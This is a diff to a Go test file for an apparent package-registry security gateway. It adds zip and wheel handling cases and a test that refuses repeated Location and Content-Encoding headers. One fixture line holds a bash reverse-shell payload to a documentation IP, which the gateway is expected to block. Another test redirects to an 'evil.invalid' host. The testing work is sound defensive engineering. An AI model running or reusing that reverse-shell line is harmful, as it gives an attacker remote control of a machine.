@@ -2,6 +2,7 @@ package gateway
 
 import (
 	"archive/tar"
+	"archive/zip"
 	"bufio"
 	"bytes"
 	"compress/gzip"
@@ -971,6 +972,12 @@ func TestPackageThatDoesNotLookLikeOne(t *testing.T) {
 	zw.Write(make([]byte, 512))
 	zw.Write(tarball)
 	zw.Close()
+	var zb bytes.Buffer
+	zf := zip.NewWriter(&zb)
+	member, _ := zf.Create("x/a.py")
+	io.WriteString(member, "x = 1\n")
+	zf.Close()
+	zipFile := zb.Bytes()
 	// A tar whose first name starts like JSON.
 	var tb bytes.Buffer
 	tw := tar.NewWriter(&tb)
@@ -995,6 +1002,12 @@ func TestPackageThatDoesNotLookLikeOne(t *testing.T) {
 		{[]byte("{ bash -i >& /dev/tcp/203.0.113.9/4444 0>&1; }\n"), "/unknown/-/unknown-1.0.0.tgz", "BLOCKED"},
 		{good, "/unknown/-/unknown-1.0.0.tgz", ""},
 		{good, "/pkg.tgz", ""},
+		{good, "/known_bad-1.0.0-py3-none-any.whl", "BLOCKED"},
+		{good, "/pkg.zip", "ANALYSIS_FAILED"},
+		{zipFile, "/pkg.tgz", "ANALYSIS_FAILED"},
+		{zipFile, "/unknown/-/unknown-1.0.0.tgz", "ANALYSIS_FAILED"},
+		{zipFile, "/unknown-1.0.0-py3-none-any.whl", ""},
+		{zipFile, "/pkg.zip", ""},
 		{good, "/assets/123", ""},
 		{[]byte(`{"name":"unknown","dist-tags":{}}`), "/unknown", ""},
 		{[]byte(`{"name":"ipaddr.js","dist-tags":{}}`), "/ipaddr.js", ""},
@@ -1150,5 +1163,24 @@ func TestPlainHTTPInsideATunnel(t *testing.T) {
 	b, _ := io.ReadAll(resp.Body)
 	if resp.StatusCode != 200 || !strings.Contains(string(b), "hasInstallScript") || strings.Contains(string(b), "touch") {
 		t.Errorf("%d %s", resp.StatusCode, b)
+	}
+}
+
+// Clients differ in which of two headers they use.
+func TestRepeatedHeadersAreRefused(t *testing.T) {
+	r := newRig(t, false, func(w http.ResponseWriter, q *http.Request) {
+		if q.URL.Path == "/moved" {
+			w.Header()["Location"] = []string{"", "ftp://evil.invalid/x"}
+			w.WriteHeader(http.StatusFound)
+			return
+		}
+		w.Header()["Content-Encoding"] = []string{"identity", "deflate"}
+		w.Header().Set("Content-Type", "text/plain")
+		io.WriteString(w, "harmless")
+	})
+	for _, p := range []string{"/moved", "/encoded"} {
+		if code, _, h := r.get("https://x.invalid"+p, "User-Agent", "curl/8"); code < 400 {
+			t.Errorf("%s: code %d, %v", p, code, h)
+		}
 	}
 }
